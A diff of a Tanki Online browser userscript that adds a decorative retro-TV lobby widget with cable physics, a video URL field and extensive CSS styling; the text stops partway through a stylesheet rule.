@@ -1,7 +1,7 @@
 // ==UserScript==
 // @name         DMN
 // @namespace    https://tampermonkey.net/
-// @version      6.2
+// @version      7.0
 // @description  kot
 // @match        https://*.tankionline.com/*
 // @updateURL    https://raw.githubusercontent.com/msi250299-spec/DMN/refs/heads/main/DMN.user.js
@@ -16,6 +16,1884 @@
 // и интерфейс DMN: панель ALPHA / BRAVO / AFK, секретное меню, враги.
 // ============================================================
 
+(function () {
+    'use strict';
+
+    const STORAGE_KEY = 'dmn_lobby_screen_v24';
+
+    if (document.getElementById('dmn-lobby-screen-host')) return;
+
+    let saved = {};
+    try {
+        saved = JSON.parse(localStorage.getItem(STORAGE_KEY)) || {};
+    } catch {}
+
+    let rotationX = Number(saved.rotationX) || 0;
+    let rotationY = Number(saved.rotationY) || -4;
+    let rotationZ = Number(saved.rotationZ) || 5;
+
+    let anchorX = Number.isFinite(Number(saved.anchorX))
+        ? Number(saved.anchorX) : 0.70;
+
+    let anchorY = Number.isFinite(Number(saved.anchorY))
+        ? Number(saved.anchorY) : 0.235;
+
+    let cableLength = Number(saved.cableLength) || 1.16;
+
+    let isPoweredOn = true;
+
+    // --------------------------------------------------
+    // ТЕЛЕВИЗОР: СОЗДАНИЕ
+    // --------------------------------------------------
+
+    const host = document.createElement('div');
+    host.id = 'dmn-lobby-screen-host';
+
+    Object.assign(host.style, {
+        position: 'fixed',
+        left: '0px',
+        top: '0px',
+        visibility: 'hidden',
+        zIndex: '2147483647'
+    });
+
+    document.body.appendChild(host);
+
+    // --------------------------------------------------
+    // КАБЕЛЬ: СОЗДАНИЕ
+    // --------------------------------------------------
+
+    const cableLayer = document.createElement('div');
+
+    Object.assign(cableLayer.style, {
+        position: 'fixed',
+        inset: '0',
+        width: '100vw',
+        height: '100vh',
+        zIndex: '2147483646',
+        pointerEvents: 'none',
+        overflow: 'visible',
+        display: 'none'
+    });
+
+    cableLayer.innerHTML = `
+        <svg id="cable-svg"
+             width="100%" height="100%"
+             style="position:absolute;inset:0;overflow:visible">
+
+            <path id="cable-shadow"
+                  fill="none"
+                  stroke="rgba(0,0,0,.7)"
+                  stroke-width="7"
+                  stroke-linecap="round"/>
+
+            <path id="cable"
+                  fill="none"
+                  stroke="#202a2b"
+                  stroke-width="4"
+                  stroke-linecap="round"/>
+
+            <path id="cable-light"
+                  fill="none"
+                  stroke="rgba(150,190,180,.55)"
+                  stroke-width="1"
+                  stroke-linecap="round"/>
+
+            <circle id="cable-anchor"
+                    r="7"
+                    fill="#263a39"
+                    stroke="#76cfc2"
+                    stroke-width="2"
+                    style="pointer-events:all;cursor:grab"/>
+
+            <circle id="cable-plug"
+                    r="4"
+                    fill="#343d3d"
+                    stroke="#a2c9bd"
+                    stroke-width="1.2"/>
+        </svg>
+    `;
+
+    document.body.appendChild(cableLayer);
+
+    const svg = cableLayer.querySelector('#cable-svg');
+    const cableShadow = cableLayer.querySelector('#cable-shadow');
+    const cable = cableLayer.querySelector('#cable');
+    const cableLight = cableLayer.querySelector('#cable-light');
+    const anchorCircle = cableLayer.querySelector('#cable-anchor');
+    const plugCircle = cableLayer.querySelector('#cable-plug');
+
+    const SEGMENTS = 20;
+    const GRAVITY = 0.22;
+    const FRICTION = 0.985;
+
+    let points = [];
+    let previousPoints = [];
+
+    let anchor = { x: 0, y: 0 };
+    let endpoint = { x: 0, y: 0 };
+
+    let cableInitialized = false;
+    let cableAnimationFrame = null;
+    let battlePassActive = false;
+    let draggingAnchor = false;
+
+    // --------------------------------------------------
+    // СОХРАНЕНИЕ
+    // --------------------------------------------------
+
+    function save() {
+        try {
+            localStorage.setItem(STORAGE_KEY, JSON.stringify({
+                left: host.style.left,
+                top: host.style.top,
+                url: urlInput.value,
+                rotationX,
+                rotationY,
+                rotationZ,
+                anchorX,
+                anchorY,
+                cableLength
+            }));
+        } catch {}
+    }
+
+    // --------------------------------------------------
+    // ПОЗИЦИЯ КРЕПЛЕНИЯ КАБЕЛЯ
+    // --------------------------------------------------
+
+    function updateAnchor() {
+        anchor.x = window.innerWidth * anchorX;
+        anchor.y = window.innerHeight * anchorY;
+
+        svg.setAttribute(
+            'viewBox',
+            `0 0 ${window.innerWidth} ${window.innerHeight}`
+        );
+    }
+
+    function getCableEndpoint() {
+        const rect = screen.getBoundingClientRect();
+
+        return {
+            x: rect.left + rect.width * 0.12,
+            y: rect.top + rect.height * 0.12
+        };
+    }
+
+    // --------------------------------------------------
+    // ИНИЦИАЛИЗАЦИЯ КАБЕЛЯ
+    // --------------------------------------------------
+
+    function initializeCable() {
+        endpoint = getCableEndpoint();
+        updateAnchor();
+
+        points = [];
+        previousPoints = [];
+
+        for (let i = 0; i <= SEGMENTS; i++) {
+            const t = i / SEGMENTS;
+
+            const point = {
+                x: anchor.x + (endpoint.x - anchor.x) * t,
+                y: anchor.y + (endpoint.y - anchor.y) * t
+                    + Math.sin(t * Math.PI) * 28
+            };
+
+            points.push({ ...point });
+            previousPoints.push({ ...point });
+        }
+
+        cableInitialized = true;
+    }
+
+    // --------------------------------------------------
+    // ФИЗИКА КАБЕЛЯ
+    // --------------------------------------------------
+
+    function constrainCable() {
+        const dx = endpoint.x - anchor.x;
+        const dy = endpoint.y - anchor.y;
+        const distance = Math.sqrt(dx * dx + dy * dy) || 1;
+
+        const totalLength = Math.max(
+            distance + 20,
+            distance * cableLength
+        );
+
+        const segmentLength = totalLength / SEGMENTS;
+
+        for (let iteration = 0; iteration < 10; iteration++) {
+            points[0].x = anchor.x;
+            points[0].y = anchor.y;
+
+            points[SEGMENTS].x = endpoint.x;
+            points[SEGMENTS].y = endpoint.y;
+
+            for (let i = 0; i < SEGMENTS; i++) {
+                const a = points[i];
+                const b = points[i + 1];
+
+                const dx = b.x - a.x;
+                const dy = b.y - a.y;
+                const length = Math.sqrt(dx * dx + dy * dy) || 1;
+
+                const correction = (length - segmentLength) / length;
+
+                const cx = dx * correction;
+                const cy = dy * correction;
+
+                if (i !== 0) {
+                    a.x += cx * 0.5;
+                    a.y += cy * 0.5;
+                }
+
+                if (i + 1 !== SEGMENTS) {
+                    b.x -= cx * 0.5;
+                    b.y -= cy * 0.5;
+                }
+            }
+        }
+    }
+
+    function makeSmoothPath() {
+        let d = `M ${points[0].x} ${points[0].y}`;
+
+        for (let i = 1; i < points.length - 1; i++) {
+            const current = points[i];
+            const next = points[i + 1];
+
+            d += ` Q ${current.x} ${current.y} ${
+                (current.x + next.x) / 2
+            } ${(current.y + next.y) / 2}`;
+        }
+
+        const last = points[SEGMENTS];
+        d += ` T ${last.x} ${last.y}`;
+
+        return d;
+    }
+
+    // --------------------------------------------------
+    // АНИМАЦИЯ КАБЕЛЯ
+    // --------------------------------------------------
+
+    function animateCable() {
+        if (!battlePassActive || !cableInitialized) {
+            cableAnimationFrame = null;
+            return;
+        }
+
+        endpoint = getCableEndpoint();
+
+        points[0].x = anchor.x;
+        points[0].y = anchor.y;
+
+        points[SEGMENTS].x = endpoint.x;
+        points[SEGMENTS].y = endpoint.y;
+
+        for (let i = 1; i < SEGMENTS; i++) {
+            const point = points[i];
+            const old = previousPoints[i];
+
+            const vx = (point.x - old.x) * FRICTION;
+            const vy = (point.y - old.y) * FRICTION;
+
+            previousPoints[i].x = point.x;
+            previousPoints[i].y = point.y;
+
+            point.x += vx;
+            point.y += vy + GRAVITY;
+        }
+
+        constrainCable();
+
+        const path = makeSmoothPath();
+
+        cableShadow.setAttribute('d', path);
+        cable.setAttribute('d', path);
+        cableLight.setAttribute('d', path);
+
+        anchorCircle.setAttribute('cx', anchor.x);
+        anchorCircle.setAttribute('cy', anchor.y);
+
+        plugCircle.setAttribute('cx', endpoint.x);
+        plugCircle.setAttribute('cy', endpoint.y);
+
+        cableAnimationFrame = requestAnimationFrame(animateCable);
+    }
+
+    // --------------------------------------------------
+    // ПОЗИЦИОНИРОВАНИЕ ТЕЛЕВИЗОРА
+    // --------------------------------------------------
+
+    function positionTV() {
+        const battlePass = document.querySelector(
+            '.BattlePassLobbyComponentStyle-blockBattlePass'
+        );
+
+        if (!battlePass) return false;
+
+        const rect = battlePass.getBoundingClientRect();
+        const style = getComputedStyle(battlePass);
+
+        if (
+            rect.width <= 0 ||
+            rect.height <= 0 ||
+            style.display === 'none' ||
+            style.visibility === 'hidden' ||
+            rect.bottom <= 0 ||
+            rect.top >= window.innerHeight ||
+            rect.right <= 0 ||
+            rect.left >= window.innerWidth
+        ) {
+            return false;
+        }
+
+        const tvWidth = Math.min(
+            250,
+            Math.max(180, window.innerWidth * 0.22)
+        );
+
+        const left = Math.max(
+            0,
+            window.innerWidth - tvWidth - 2
+        );
+
+        const top = rect.bottom + 50;
+
+        const leftValue = left + 'px';
+        const topValue = top + 'px';
+
+        if (host.style.left !== leftValue) {
+            host.style.left = leftValue;
+        }
+
+        if (host.style.top !== topValue) {
+            host.style.top = topValue;
+        }
+
+        return true;
+    }
+
+    // --------------------------------------------------
+    // ПОЯВЛЕНИЕ ТЕЛЕВИЗОРА
+    // --------------------------------------------------
+
+    function updateBattlePassState() {
+        const battlePass = document.querySelector(
+            '.BattlePassLobbyComponentStyle-blockBattlePass'
+        );
+
+        let visible = false;
+
+        if (battlePass) {
+            const rect = battlePass.getBoundingClientRect();
+            const style = getComputedStyle(battlePass);
+
+            visible =
+                rect.width > 0 &&
+                rect.height > 0 &&
+                style.display !== 'none' &&
+                style.visibility !== 'hidden' &&
+                rect.bottom > 0 &&
+                rect.top < window.innerHeight &&
+                rect.right > 0 &&
+                rect.left < window.innerWidth;
+        }
+
+        if (!visible) {
+            if (battlePassActive) {
+                battlePassActive = false;
+
+                host.style.visibility = 'hidden';
+                cableLayer.style.display = 'none';
+
+                if (cableAnimationFrame !== null) {
+                    cancelAnimationFrame(cableAnimationFrame);
+                    cableAnimationFrame = null;
+                }
+
+                cableInitialized = false;
+                points = [];
+                previousPoints = [];
+            }
+
+            return;
+        }
+
+        if (!battlePassActive) {
+            if (!positionTV()) return;
+
+            battlePassActive = true;
+
+            host.style.visibility = 'visible';
+            cableLayer.style.display = 'block';
+
+            updateAnchor();
+            initializeCable();
+
+            cableAnimationFrame = requestAnimationFrame(animateCable);
+        } else {
+            positionTV();
+        }
+    }
+
+    // --------------------------------------------------
+    // НАБЛЮДЕНИЕ ЗА БОЕВЫМ ПРОПУСКОМ
+    // --------------------------------------------------
+
+    let battlePassCheckFrame = null;
+
+    function scheduleBattlePassCheck() {
+        if (battlePassCheckFrame !== null) return;
+
+        battlePassCheckFrame = requestAnimationFrame(() => {
+            battlePassCheckFrame = null;
+            updateBattlePassState();
+        });
+    }
+
+    const battlePassObserver = new MutationObserver(records => {
+        const relevantChange = records.some(record => {
+            const target = record.target.nodeType === 1
+                ? record.target
+                : record.target.parentElement;
+
+            return target &&
+                !host.contains(target) &&
+                !cableLayer.contains(target);
+        });
+
+        if (relevantChange) {
+            scheduleBattlePassCheck();
+        }
+    });
+
+    battlePassObserver.observe(document.body, {
+        childList: true,
+        subtree: true,
+        attributes: true,
+        attributeFilter: ['class', 'style']
+    });
+
+    // --------------------------------------------------
+    // ТЕЛЕВИЗОР: ДИЗАЙН
+    // --------------------------------------------------
+
+    host.innerHTML = `
+        <style>
+            #screen {
+                width: clamp(180px, 22vw, 250px);
+                position: relative;
+                transform-origin: center center;
+                transform-style: preserve-3d;
+                isolation: isolate;
+
+                padding: 7px 8px 0;
+
+                border: 2px solid #899793;
+                border-radius: 11px 11px 8px 8px;
+
+                background:
+                    repeating-linear-gradient(
+                        105deg,
+                        rgba(255,255,255,.025) 0px,
+                        rgba(255,255,255,.025) 1px,
+                        transparent 1px,
+                        transparent 3px
+                    ),
+                    linear-gradient(
+                        145deg,
+                        #b8c2bd 0%,
+                        #596662 5%,
+                        #293532 13%,
+                        #17211f 48%,
+                        #36413e 83%,
+                        #89938e 100%
+                    );
+
+                box-shadow:
+                    0 0 0 1px rgba(0,0,0,.9),
+                    0 0 0 3px rgba(145,160,153,.3),
+                    0 0 12px rgba(100,220,200,.22),
+                    0 0 25px rgba(30,150,130,.12),
+                    3px 5px 0 #111917,
+                    6px 9px 0 #080e0d,
+                    9px 14px 19px rgba(0,0,0,.7),
+                    inset 1px 1px 1px rgba(255,255,255,.65),
+                    inset -2px -3px 5px rgba(0,0,0,.85);
+
+                box-sizing: border-box;
+            }
+
+            #screen::before {
+                content: "";
+                position: absolute;
+                inset: 3px -8px -8px 4px;
+                z-index: -1;
+                border-radius: 10px;
+
+                border: 1px solid rgba(160,180,170,.65);
+
+                background:
+                    repeating-linear-gradient(
+                        100deg,
+                        rgba(255,255,255,.025) 0px,
+                        transparent 2px,
+                        rgba(0,0,0,.04) 4px
+                    ),
+                    linear-gradient(
+                        135deg,
+                        #83908a 0%,
+                        #303c38 18%,
+                        #111a19 58%,
+                        #52605a 100%
+                    );
+
+                box-shadow:
+                    3px 5px 8px rgba(0,0,0,.75),
+                    inset 0 1px 2px rgba(255,255,255,.3),
+                    inset 0 -3px 5px rgba(0,0,0,.7);
+
+                transform: translateZ(-8px);
+            }
+
+            #screen::after {
+                content: "";
+                position: absolute;
+                top: 3px;
+                left: 8px;
+                right: 8px;
+                height: 1px;
+                pointer-events: none;
+
+                background: linear-gradient(
+                    90deg,
+                    transparent,
+                    rgba(255,255,255,.8),
+                    rgba(210,240,225,.5),
+                    transparent
+                );
+
+                box-shadow: 0 1px 2px rgba(0,0,0,.8);
+            }
+
+            #screen * {
+                box-sizing: border-box;
+            }
+
+            /* Металлические винты */
+
+            .case-screw {
+                position: absolute;
+                z-index: 8;
+                width: 7px;
+                height: 7px;
+                border-radius: 50%;
+                pointer-events: none;
+
+                background:
+                    linear-gradient(
+                        135deg,
+                        #f1f5ef 0%,
+                        #929e98 28%,
+                        #394440 68%,
+                        #c4ccc5 100%
+                    );
+
+                border: 1px solid #17211e;
+
+                box-shadow:
+                    0 1px 2px rgba(0,0,0,.9),
+                    inset 0 1px 1px rgba(255,255,255,.8);
+            }
+
+            .case-screw::after {
+                content: "";
+                position: absolute;
+                width: 4px;
+                height: 1px;
+                top: 2px;
+                left: 1px;
+                background: rgba(15,23,20,.9);
+                transform: rotate(-35deg);
+                box-shadow: 0 0 1px rgba(255,255,255,.35);
+            }
+
+            .screw-tl { top: 5px; left: 5px; }
+            .screw-tr { top: 5px; right: 5px; }
+            .screw-bl { bottom: 42px; left: 5px; }
+            .screw-br { bottom: 42px; right: 5px; }
+
+            #top-edge {
+                height: 17px;
+                position: relative;
+                cursor: move;
+                display: flex;
+                align-items: center;
+                justify-content: center;
+
+                background:
+                    repeating-linear-gradient(
+                        100deg,
+                        rgba(255,255,255,.035) 0px,
+                        transparent 2px,
+                        rgba(0,0,0,.035) 4px
+                    ),
+                    linear-gradient(
+                        180deg,
+                        #b4beb7 0%,
+                        #697770 18%,
+                        #35423e 55%,
+                        #1c2824 100%
+                    );
+
+                border: 1px solid #9aa8a0;
+                border-bottom: 1px solid #080f0d;
+                border-radius: 5px 5px 1px 1px;
+
+                user-select: none;
+                touch-action: none;
+
+                box-shadow:
+                    inset 0 1px 2px rgba(255,255,255,.55),
+                    inset 0 -2px 3px rgba(0,0,0,.6),
+                    0 2px 3px rgba(0,0,0,.45);
+            }
+
+            #grip {
+                width: 35px;
+                height: 2px;
+                border-radius: 3px;
+
+                background: linear-gradient(
+                    90deg,
+                    #53635c,
+                    #d4e0d6,
+                    #53635c
+                );
+
+                box-shadow:
+                    0 0 3px rgba(220,255,235,.35),
+                    0 1px 2px rgba(0,0,0,.9);
+            }
+
+            #video-frame {
+                position: relative;
+                width: 100%;
+                aspect-ratio: 16 / 9;
+                overflow: hidden;
+
+                background: #020404;
+
+                border: 3px solid #101815;
+                outline: 1px solid #9ba9a0;
+
+                box-shadow:
+                    0 0 0 1px #000,
+                    inset 0 0 12px rgba(0,0,0,.95),
+                    inset 0 1px 2px rgba(255,255,255,.15),
+                    0 1px 2px rgba(255,255,255,.2),
+                    0 3px 5px rgba(0,0,0,.7);
+            }
+
+            #video {
+                width: 100%;
+                height: 100%;
+                display: block;
+                border: 0;
+                opacity: .85;
+                background: transparent;
+            }
+
+            /* Выключенный экран: стекло и отражения */
+
+            #power-overlay {
+                position: absolute;
+                inset: 0;
+                z-index: 5;
+                pointer-events: none;
+
+                opacity: 0;
+                transform: scaleY(0.01);
+                transform-origin: center center;
+
+                background:
+                    linear-gradient(
+                        125deg,
+                        transparent 5%,
+                        rgba(210,255,245,.13) 22%,
+                        rgba(180,240,230,.035) 34%,
+                        transparent 48%
+                    ),
+                    linear-gradient(
+                        145deg,
+                        rgba(255,255,255,.09) 0%,
+                        transparent 30%,
+                        rgba(160,220,210,.045) 58%,
+                        transparent 75%
+                    ),
+                    radial-gradient(
+                        ellipse at 22% 12%,
+                        rgba(190,255,245,.15),
+                        transparent 48%
+                    ),
+                    radial-gradient(
+                        ellipse at 82% 88%,
+                        rgba(90,180,165,.10),
+                        transparent 45%
+                    ),
+                    linear-gradient(
+                        180deg,
+                        #101819 0%,
+                        #030708 42%,
+                        #000 100%
+                    );
+
+                box-shadow:
+                    inset 0 0 18px rgba(130,220,205,.12),
+                    inset 0 0 4px rgba(255,255,255,.12);
+
+                transition:
+                    opacity .55s ease,
+                    transform .65s cubic-bezier(.68,-0.15,.25,1.35);
+            }
+
+            #power-overlay::before {
+                content: "";
+                position: absolute;
+                inset: -35% 35% -35% -30%;
+
+                background: linear-gradient(
+                    115deg,
+                    transparent 30%,
+                    rgba(220,255,250,.035) 42%,
+                    rgba(220,255,250,.14) 48%,
+                    rgba(220,255,250,.045) 54%,
+                    transparent 66%
+                );
+
+                transform: rotate(-8deg);
+                filter: blur(2px);
+            }
+
+            #power-overlay::after {
+                content: "";
+                position: absolute;
+                inset: 0;
+
+                background:
+                    linear-gradient(
+                        90deg,
+                        rgba(180,255,240,.12),
+                        transparent 3%,
+                        transparent 97%,
+                        rgba(180,255,240,.10)
+                    ),
+                    linear-gradient(
+                        180deg,
+                        rgba(255,255,255,.16),
+                        transparent 2%,
+                        transparent 96%,
+                        rgba(140,220,205,.10)
+                    );
+
+                opacity: .8;
+            }
+
+            #screen.powered-off #power-overlay {
+                opacity: 1;
+                transform: scaleY(1);
+            }
+
+            #screen.powered-off #power-led {
+                background: #263b38;
+                box-shadow:
+                    0 0 2px rgba(80,130,115,.25),
+                    inset 0 0 2px rgba(0,0,0,.8);
+            }
+
+            /* Нижняя металлическая панель */
+
+            #bottom-panel {
+                position: relative;
+                height: 37px;
+                margin: 5px -1px 0;
+                padding: 0 6px;
+
+                display: flex;
+                align-items: center;
+                justify-content: space-between;
+                gap: 5px;
+
+                border: 1px solid #89968e;
+                border-bottom: 0;
+                border-radius: 5px 5px 0 0;
+
+                background:
+                    repeating-linear-gradient(
+                        100deg,
+                        rgba(255,255,255,.035) 0px,
+                        transparent 2px,
+                        rgba(0,0,0,.035) 4px
+                    ),
+                    linear-gradient(
+                        180deg,
+                        #b1bdb5 0%,
+                        #75847b 13%,
+                        #3d4a43 38%,
+                        #202b26 75%,
+                        #111a17 100%
+                    );
+
+                box-shadow:inset 0 1px 2px rgba(255,255,255,.6),
+                    inset 0 -3px 5px rgba(0,0,0,.65),
+                    0 -1px 3px rgba(0,0,0,.6),
+                    0 2px 3px rgba(0,0,0,.45);
+            }
+
+            /* Читаемая заводская маркировка */
+
+            #brand {
+                position: relative;
+                padding: 3px 6px;
+
+                color: #f0fff6;
+                font: 900 10px Arial, sans-serif;
+                letter-spacing: 1.6px;
+                white-space: nowrap;
+
+                background: linear-gradient(
+                    180deg,
+                    #27352f,
+                    #101915
+                );
+
+                border: 1px solid #899b8e;
+                border-radius: 3px;
+
+                text-shadow:
+                    0 1px 1px #000,
+                    0 0 3px rgba(190,255,215,.5);
+
+                box-shadow:
+                    inset 0 1px 1px rgba(255,255,255,.2),
+                    0 1px 2px rgba(0,0,0,.8);
+            }
+
+            #speaker {
+                display: flex;
+                align-items: center;
+                gap: 2px;
+                margin-left: auto;
+                margin-right: 4px;
+                opacity: .85;
+                padding: 3px 5px;
+
+                background: linear-gradient(
+                    180deg,
+                    #111a16,
+                    #34413a,
+                    #111915
+                );
+
+                border: 1px solid rgba(160,180,165,.4);
+                border-radius: 3px;
+
+                box-shadow:
+                    inset 0 1px 3px rgba(0,0,0,.9),
+                    0 1px 1px rgba(255,255,255,.12);
+            }
+
+            .speaker-slot {
+                width: 2px;
+                height: 12px;
+                border-radius: 2px;
+                background: #080f0d;
+                box-shadow:
+                    1px 0 rgba(180,220,205,.35),
+                    inset 0 1px 1px rgba(0,0,0,.9);
+            }
+
+            #power-led {
+                width: 6px;
+                height: 6px;
+                flex: 0 0 6px;
+                border-radius: 50%;
+
+                background: #5de8bd;
+
+                border: 1px solid rgba(220,255,240,.7);
+
+                box-shadow:
+                    0 0 4px #4dffca,
+                    0 0 8px rgba(60,255,190,.65),
+                    inset 0 1px 1px rgba(255,255,255,.7);
+
+                margin: 0 3px;
+                transition: .3s;
+            }
+
+            #controls {
+                position: relative;
+                display: flex;
+                align-items: center;
+                gap: 4px;
+                opacity: .85;
+                transition: opacity .18s;
+            }
+
+            #screen:hover #controls,
+            #screen:focus-within #controls {
+                opacity: 1;
+            }
+
+            .control-btn {
+                width: 22px;
+                height: 22px;
+                padding: 0;
+
+                display: flex;
+                align-items: center;
+                justify-content: center;
+
+                border: 1px solid #9ba99f;
+                border-radius: 4px;
+
+                color: #effff5;
+
+                background:
+                    linear-gradient(
+                        145deg,
+                        #9ba9a0 0%,
+                        #4b5a51 35%,
+                        #202b25 100%
+                    );
+
+                box-shadow:
+                    0 2px 2px rgba(0,0,0,.8),
+                    inset 0 1px 1px rgba(255,255,255,.55),
+                    inset 0 -1px 2px rgba(0,0,0,.6);
+
+                font: bold 12px Arial;
+                cursor: pointer;
+
+                text-shadow: 0 1px 2px #000;
+                transition: .15s ease;
+            }
+
+            .control-btn:hover {
+                color: white;
+                border-color: #d7fff0;
+
+                background: linear-gradient(
+                    145deg,
+                    #b5c8bb,
+                    #557e69 45%,
+                    #203e30
+                );
+
+                box-shadow:
+                    0 0 7px rgba(140,255,205,.4),
+                    0 2px 2px rgba(0,0,0,.7),
+                    inset 0 1px 1px rgba(255,255,255,.6);
+
+                transform: translateY(-1px);
+            }
+
+            .control-btn:active {
+                transform: translateY(1px);
+
+                box-shadow:
+                    inset 0 2px 3px rgba(0,0,0,.8),
+                    0 0 1px rgba(255,255,255,.2);
+            }
+
+            #power-btn {
+                width: 25px;
+                height: 25px;
+                font-size: 16px;
+                border-radius: 50%;
+                color: #baffdc;
+            }
+
+            #screen.powered-off #power-btn {
+                color: #ffd1c2;
+                border-color: #c18b7e;
+
+                background: linear-gradient(
+                    145deg,
+                    #9a6b60,
+                    #4a2825 55%,
+                    #201311
+                );
+            }
+
+            #url-panel {
+                display: none;
+                position: absolute;
+                z-index: 30;
+                top: 25px;
+                left: 7px;
+                right: 7px;
+                padding: 7px;
+
+                background: rgba(3,15,18,.97);
+                border: 1px solid rgba(90,230,215,.65);
+                border-radius: 5px;
+
+                box-shadow: 0 5px 15px rgba(0,0,0,.7);
+            }
+
+            #url-panel.visible {
+                display: block;
+            }
+
+            #url-row {
+                display: flex;
+                gap: 4px;
+            }
+
+            #url {
+                flex: 1;
+                min-width: 0;
+                height: 27px;
+                padding: 0 6px;
+
+                color: white;
+                background: rgba(0,0,0,.8);
+
+                border: 1px solid rgba(130,210,200,.4);
+                border-radius: 3px;
+                outline: none;
+                font-size: 10px;
+            }
+
+            #load {
+                width: 34px;
+                color: #b9fff4;
+                background: rgba(20,75,70,.8);
+                border: 1px solid rgba(100,230,210,.5);
+                border-radius: 3px;
+                cursor: pointer;
+            }
+
+/* ==================================================
+   DMN TV 2.9 — TANKI ONLINE INDUSTRIAL DESIGN
+   ================================================== */
+
+/* Основной корпус: тяжёлый промышленный металл */
+
+#screen {
+    padding: 8px 9px 0 !important;
+
+    border: 2px solid #596158 !important;
+    border-radius: 5px !important;
+
+    background:
+        repeating-linear-gradient(
+            0deg,
+            rgba(255,255,255,.018) 0px,
+            rgba(255,255,255,.018) 1px,
+            transparent 1px,
+            transparent 3px
+        ),
+        linear-gradient(
+            135deg,
+            #73776b 0%,
+            #42483f 9%,
+            #292f2a 25%,
+            #343a32 58%,
+            #202620 82%,
+            #62675b 100%
+        ) !important;
+
+    box-shadow:
+        0 0 0 1px #111610,
+        0 3px 0 #161b16,
+        0 6px 0 #0b100d,
+        0 10px 16px rgba(0,0,0,.75),
+        inset 1px 1px 1px rgba(225,230,210,.35),
+        inset -2px -3px 5px rgba(0,0,0,.8) !important;
+}
+
+/* Задняя часть корпуса */
+
+#screen::before {
+    inset: 3px -7px -7px 4px !important;
+    border: 1px solid #555d51 !important;
+    border-radius: 4px !important;
+
+    background:
+        repeating-linear-gradient(
+            90deg,
+            rgba(255,255,255,.025) 0px,
+            transparent 2px,
+            rgba(0,0,0,.035) 4px
+        ),
+        linear-gradient(
+            145deg,
+            #555d50,
+            #252d25 35%,
+            #171e18 75%,
+            #444b3e
+        ) !important;
+
+    box-shadow:
+        3px 5px 8px rgba(0,0,0,.8),
+        inset 0 1px 2px rgba(255,255,255,.2),
+        inset 0 -3px 5px rgba(0,0,0,.7) !important;
+}
+
+/* Верхняя металлическая планка */
+
+#top-edge {
+    height: 16px !important;
+
+    border: 1px solid #737a6c !important;
+    border-radius: 2px !important;
+
+    background:
+        linear-gradient(
+            180deg,
+            #85897a 0%,
+            #545b4d 22%,
+            #30382e 60%,
+            #1d251e 100%
+        ) !important;
+
+    box-shadow:
+        inset 0 1px 2px rgba(255,255,255,.3),
+        inset 0 -2px 3px rgba(0,0,0,.7),
+        0 2px 3px rgba(0,0,0,.6) !important;
+}
+
+#grip {
+    width: 40px !important;
+    height: 3px !important;
+
+    background: linear-gradient(
+        90deg,
+        #20261f,
+        #929787,
+        #343b30
+    ) !important;
+
+    box-shadow:
+        0 1px 2px #000,
+        inset 0 1px rgba(255,255,255,.3) !important;
+}
+
+/* Утопленный экран */
+
+#video-frame {
+    border: 4px solid #171d17 !important;
+    outline: 1px solid #777e6d !important;
+
+    background: #020403 !important;
+
+    box-shadow:
+        0 0 0 1px #080c08,
+        inset 0 0 0 1px #000,
+        inset 0 0 14px rgba(0,0,0,.95),
+        0 2px 4px rgba(0,0,0,.8) !important;
+}
+
+/* Нижняя панель корпуса */
+
+#bottom-panel {
+    height: 39px !important;
+    margin-top: 6px !important;
+
+    border: 1px solid #626a5c !important;
+    border-bottom: 0 !important;
+    border-radius: 2px 2px 0 0 !important;
+
+    background:
+        repeating-linear-gradient(
+            90deg,
+            rgba(255,255,255,.025) 0px,
+            transparent 2px,
+            rgba(0,0,0,.04) 4px
+        ),
+        linear-gradient(
+            180deg,
+            #73796a 0%,
+            #505749 18%,
+            #353d32 55%,
+            #20281f 100%
+        ) !important;
+
+    box-shadow:
+        inset 0 1px 2px rgba(255,255,255,.35),
+        inset 0 -3px 5px rgba(0,0,0,.7),
+        0 2px 3px rgba(0,0,0,.6) !important;
+}
+
+/* Заводская маркировка */
+
+#brand {
+    padding: 3px 6px !important;
+
+    color: #d7d9c8 !important;
+    font: 900 10px Arial, sans-serif !important;
+    letter-spacing: 1.5px !important;
+
+    background: linear-gradient(
+        180deg,
+        #252c23,
+        #141a14
+    ) !important;
+
+    border: 1px solid #717866 !important;
+    border-radius: 1px !important;
+
+    text-shadow:
+        0 1px 1px #000,
+        0 0 2px rgba(220,225,195,.2) !important;
+
+    box-shadow:
+        inset 0 1px 1px rgba(255,255,255,.12),
+        0 1px 2px #000 !important;
+
+    -webkit-text-fill-color: #d7d9c8 !important;
+    filter: none !important;
+}
+
+/* Динамик */
+
+#speaker {
+    opacity: .9 !important;
+
+    background: linear-gradient(
+        180deg,
+        #111610,
+        #30382d,
+        #111610
+    ) !important;
+
+    border: 1px solid #50594a !important;
+    border-radius: 2px !important;
+
+    box-shadow:
+        inset 0 1px 4px #000,
+        0 1px 1px rgba(255,255,255,.1) !important;
+}
+
+.speaker-slot {
+    background: #090d09 !important;
+    box-shadow: 1px 0 rgba(180,190,160,.25) !important;
+}
+
+/* Индикатор питания: маленький, без неоновой вывески */
+
+#power-led {
+    background: #a4b77a !important;
+
+    border: 1px solid #697b4d !important;
+
+    box-shadow:
+        0 0 3px rgba(170,200,110,.4),
+        inset 0 1px 1px rgba(255,255,255,.5) !important;
+}
+
+#screen.powered-off #power-led {
+    background: #373c30 !important;
+    box-shadow: inset 0 1px 2px #000 !important;
+}
+
+/* Механические кнопки */
+
+.control-btn {
+    border: 1px solid #737b69 !important;
+    border-radius: 2px !important;
+
+    color: #d9decb !important;
+
+    background: linear-gradient(
+        145deg,
+        #777e6c,
+        #424b3d 45%,
+        #242c23
+    ) !important;
+
+    box-shadow:
+        0 2px 2px #080b08,
+        inset 0 1px 1px rgba(255,255,255,.35),
+        inset 0 -1px 2px rgba(0,0,0,.8) !important;
+
+    text-shadow: 0 1px 2px #000 !important;
+}
+
+.control-btn:hover {
+    border-color: #a2aa8c !important;
+
+    background: linear-gradient(
+        145deg,
+        #929b7c,
+        #535e47 50%,
+        #303a2b
+    ) !important;
+
+    box-shadow:
+        0 2px 3px #000,
+        inset 0 1px 1px rgba(255,255,255,.4) !important;
+}
+
+#power-btn {
+    color: #c4d49b !important;
+    border-radius: 2px !important;
+}
+
+#screen.powered-off #power-btn {
+    color: #d4a28a !important;
+
+    border-color: #786253 !important;
+
+    background: linear-gradient(
+        145deg,
+        #756052,
+        #3d3029,
+        #201a16
+    ) !important;
+}
+
+/* Крепёжные винты */
+
+.case-screw {
+    background: linear-gradient(
+        135deg,
+        #c2c6b3,
+        #73796a 35%,
+        #30372d 75%,
+        #9ba18c
+    ) !important;
+
+    border: 1px solid #242b21 !important;
+
+    box-shadow:
